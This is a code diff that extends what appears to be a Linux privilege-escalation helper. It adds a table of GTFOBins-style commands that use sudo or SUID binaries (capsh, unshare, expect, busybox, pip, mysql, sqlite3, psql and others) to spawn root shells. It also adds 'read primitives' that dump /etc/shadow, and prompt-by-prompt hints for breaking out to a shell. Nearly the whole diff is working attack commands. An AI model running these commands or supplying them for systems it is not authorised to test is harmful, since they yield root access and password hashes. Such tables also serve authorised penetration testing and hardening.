@@ -106,11 +106,42 @@ GTFOBINS: dict[str, dict[str, str]] = {
     "timeout": {"sudo": "sudo {p} --foreground 7d /bin/sh"},
     "stdbuf": {"sudo": "sudo {p} -i0 /bin/sh"},
     "watch": {"sudo": "sudo {p} -x sh -c 'reset; exec sh 1>&0 2>&0'"},
+    # --- more shell spawners -----------------------------------------------
+    "capsh": {"sudo": "sudo {p} --gid=0 --uid=0 --", "suid": "{p} --gid=0 --uid=0 --"},
+    "aa-exec": {"sudo": "sudo {p} /bin/sh"},
+    "setarch": {"sudo": "sudo {p} $(arch) /bin/sh", "suid": "{p} $(arch) /bin/sh -p"},
+    "unshare": {"sudo": "sudo {p} -r /bin/sh", "suid": "{p} -r /bin/sh"},
+    "chroot": {"sudo": "sudo {p} / /bin/sh"},
+    "tmux": {"sudo": "sudo {p}"},
+    "expect": {"sudo": "sudo {p} -c 'spawn /bin/sh;interact'", "suid": "{p} -c 'spawn /bin/sh;interact'"},
+    "tclsh": {"sudo": "sudo {p}"},
+    "csh": {"sudo": "sudo {p}", "suid": "{p} -b"},
+    "tcsh": {"sudo": "sudo {p}", "suid": "{p} -b"},
+    "fish": {"sudo": "sudo {p}", "suid": "{p}"},
+    "ash": {"sudo": "sudo {p}", "suid": "{p}"},
+    "busybox": {"sudo": "sudo {p} sh", "suid": "{p} sh"},
+    "start-stop-daemon": {"sudo": "sudo {p} -n x -S -x /bin/sh -- -p",
+                          "suid": "{p} -n x -S -x /bin/sh -- -p"},
+    "rsync": {"sudo": "sudo {p} -e 'sh -c \"sh 0<&2 1>&2\"' 127.0.0.1:/dev/null"},
+    "mysql": {"sudo": "sudo {p} -e '\\! /bin/sh'"},
+    "sqlite3": {"sudo": "sudo {p} /dev/null '.shell /bin/sh'"},
+    "psql": {"sudo": "sudo {p}"},
+    "pip": {"sudo": "TF=$(mktemp -d); echo \"import os;os.execl('/bin/sh','sh')\" > $TF/setup.py; sudo {p} install $TF"},
+    # --- read primitives: run as root to read any file (e.g. dump /etc/shadow) ---
+    "cat": {"sudo": "sudo {p} /etc/shadow"},
+    "head": {"sudo": "sudo {p} /etc/shadow"},
+    "tail": {"sudo": "sudo {p} -n+1 /etc/shadow"},
+    "base64": {"sudo": "sudo {p} /etc/shadow | base64 -d"},
+    "base32": {"sudo": "sudo {p} /etc/shadow | base32 -d"},
+    "xxd": {"sudo": "sudo {p} /etc/shadow | xxd -r"},
+    "od": {"sudo": "sudo {p} -An -c /etc/shadow"},
+    "hexdump": {"sudo": "sudo {p} -C /etc/shadow"},
 }
 
 # Binaries whose exploit is a file read/write primitive, not a direct shell.
 # Flag them clearly so the user knows to expect manual steps.
 WRITE_PRIMITIVE = {"cp", "tee", "dd", "sed", "dmtr", "vim", "nano", "ed"}
+READ_PRIMITIVE = {"cat", "head", "tail", "base64", "base32", "xxd", "od", "hexdump"}
 
 # Binaries that need an interactive follow-up keystroke after the command runs.
 HINTS = {
@@ -122,12 +153,14 @@ HINTS = {
     "nano": "press ^R then ^X and run:  reset; sh 1>&0 2>&0",
     "ed": "type:  !/bin/sh",
     "vi": "if :! is blocked, try:  :set shell=/bin/sh  then  :shell",
+    "psql": "at the prompt, type:  \\! /bin/sh",
+    "tclsh": "at the % prompt, type:  exec /bin/sh <@stdin >@stdout 2>@stderr",
 }
 
 
 # Distro-specific names that are really a known binary.
 ALIASES = {"vim.basic": "vim", "vim.tiny": "vim", "view": "vim", "rview": "vim",
-           "mawk": "awk", "python3m": "python3", "busybox": "sh"}
+           "mawk": "awk", "python3m": "python3"}
 
 
 def normalise(name: str) -> str:
